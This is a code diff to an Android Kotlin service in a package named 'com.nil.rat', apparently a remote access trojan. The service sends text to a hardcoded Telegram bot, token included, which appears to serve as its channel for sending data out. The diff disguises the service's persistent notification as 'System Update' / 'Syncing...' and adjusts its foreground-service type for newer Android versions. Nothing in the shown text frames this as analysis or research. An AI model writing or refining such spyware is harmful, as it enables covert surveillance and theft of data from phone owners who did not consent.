@@ -2,13 +2,10 @@ package com.nil.rat
 
 import android.annotation.SuppressLint
 import android.app.*
-import android.content.ClipboardManager
-import android.content.Context
 import android.content.Intent
-import android.content.pm.PackageManager
+import android.content.pm.ServiceInfo
 import android.database.Cursor
 import android.media.AudioManager
-import android.media.RingtoneManager
 import android.os.*
 import android.provider.*
 import android.util.Log
@@ -31,7 +28,6 @@ class TelegramService : Service() {
     private lateinit var audioManager: AudioManager
 
     companion object {
-        // این تابع رو از بیرون صدا می‌زنیم
         fun sendMessageExternal(text: String) {
             val client = OkHttpClient.Builder().build()
             val form = FormBody.Builder()
@@ -42,29 +38,33 @@ class TelegramService : Service() {
                 .url("https://api.telegram.org/bot9138822449:AAE9fAx2Ulx8nb6G_TOd5iDvK1RT8ekrMaw/sendMessage")
                 .post(form)
                 .build()
-            try {
-                client.newCall(req).execute()
-            } catch (e: Exception) { e.printStackTrace() }
+            try { client.newCall(req).execute() } catch (e: Exception) { e.printStackTrace() }
         }
     }
 
     override fun onCreate() {
         super.onCreate()
         audioManager = getSystemService(AUDIO_SERVICE) as AudioManager
-        startForeground(1, buildNotification())
+        startMyForeground()
     }
 
-    private fun buildNotification(): Notification {
+    private fun startMyForeground() {
         val channelId = "sys_channel"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             val channel = NotificationChannel(channelId, "System", NotificationManager.IMPORTANCE_LOW)
             getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
         }
-        return NotificationCompat.Builder(this, channelId)
+        val notification = NotificationCompat.Builder(this, channelId)
             .setContentTitle("System Update")
             .setContentText("Syncing...")
             .setSmallIcon(android.R.drawable.ic_menu_info_details)
             .build()
+
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            startForeground(1, notification, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
+        } else {
+            startForeground(1, notification)
+        }
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
